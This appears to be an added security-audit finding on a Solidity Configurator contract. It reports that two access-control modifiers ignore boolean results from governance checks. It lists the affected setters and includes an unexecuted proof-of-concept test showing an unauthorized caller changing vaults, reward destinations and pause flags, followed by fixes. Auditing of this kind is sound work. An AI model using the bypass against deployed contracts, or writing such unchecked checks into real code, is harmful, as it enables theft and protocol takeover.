@@ -1,0 +1,97 @@
+### 1. Unchecked authorization results in `onlyRole` and `checkRole` — lines 153–161
+
+**Reason:** Both modifiers call governance functions returning `bool`, but discard the result. If an unauthorized caller receives `false` rather than a revert, execution continues into the protected function.
+
+This affects every governance-restricted setter:
+
+| Vulnerable function | Lines | Unauthorized capability |
+|---|---:|---|
+| `initToken` | 166–169 | Set token addresses while uninitialized |
+| `setMintVault` | 177–179 | Authorize or disable vaults |
+| `setMintVaultMaxSupply` | 187–189 | Change vault minting limits |
+| `setBadCollateralRatio` | 194–198 | Change liquidation thresholds |
+| `setProtocolRewardsPool` | 205–208 | Replace the rewards destination |
+| `setEUSDMiningIncentives` | 215–218 | Replace the mining-incentives contract |
+| `setvaultBurnPaused` | 226–228 | Pause or resume repayment |
+| `setPremiumTradingEnabled` | 235–237 | Change premium-trading configuration |
+| `setvaultMintPaused` | 245–247 | Pause or resume minting |
+| `setRedemptionFee` | 254–258 | Change redemption fees |
+| `setSafeCollateralRatio` | 266–274 | Change collateral requirements |
+| `setBorrowApy` | 281–285 | Change borrowing fees |
+| `setKeeperRatio` | 292–296 | Change liquidation rewards |
+| `setTokenMiner` | 303–308 | Grant or revoke mining permissions |
+| `setMaxStableRatio` | 314–317 | Change the eUSD locking limit |
+| `setFlashloanFee` | 321–325 | Change flash-loan fees |
+| `setProtocolRewardsToken` | 329–331 | Replace the rewards stablecoin |
+
+Existing numerical bounds still apply, but do not enforce authorization.
+
+**Important qualification:** The actual `GovernanceTimelock` implementation was not supplied. If it always reverts on unauthorized calls, these modifiers do enforce access control indirectly. Therefore, exploitation is conditional on its denial behavior.
+
+#### Proof of concept
+
+This unexecuted Solidity test demonstrates the bypass when governance returns `false` on denial:
+
+```solidity
+pragma solidity ^0.8.17;
+
+import "./Configurator.sol";
+
+contract DenyAllGovernance is IGovernanceTimelock {
+    function checkRole(bytes32, address)
+        external pure override returns (bool)
+    {
+        return false;
+    }
+
+    function checkOnlyRole(bytes32, address)
+        external pure override returns (bool)
+    {
+        return false;
+    }
+}
+
+contract ConfiguratorAccessControlTest {
+    function testUnauthorizedConfigurationChanges() public {
+        Configurator cfg = new Configurator(
+            address(new DenyAllGovernance()),
+            address(0)
+        );
+
+        address attacker = address(this);
+        assert(!cfg.hasRole(cfg.DAO(), attacker));
+        assert(!cfg.hasRole(cfg.TIMELOCK(), attacker));
+        assert(!cfg.hasRole(cfg.ADMIN(), attacker));
+
+        // DAO-only operation nevertheless succeeds.
+        cfg.setMintVault(attacker, true);
+        assert(cfg.mintVault(attacker));
+
+        // TIMELOCK operation nevertheless succeeds.
+        cfg.setProtocolRewardsPool(attacker);
+        assert(cfg.getProtocolRewardsPool() == attacker);
+
+        // ADMIN operation nevertheless succeeds.
+        cfg.setvaultMintPaused(attacker, true);
+        assert(cfg.vaultMintPaused(attacker));
+    }
+}
+```
+
+**Fix:** Require successful authorization in both modifiers:
+
+```solidity
+require(
+    GovernanceTimelock.checkOnlyRole(role, msg.sender),
+    "Unauthorized"
+);
+```
+
+```solidity
+require(
+    GovernanceTimelock.checkRole(role, msg.sender),
+    "Unauthorized"
+);
+```
+
+No additional access-control vulnerability is established by the supplied file alone: `becomeRedemptionProvider` changes only the caller’s status, and permissionless reward refresh/distribution does not inherently demonstrate unauthorized control.
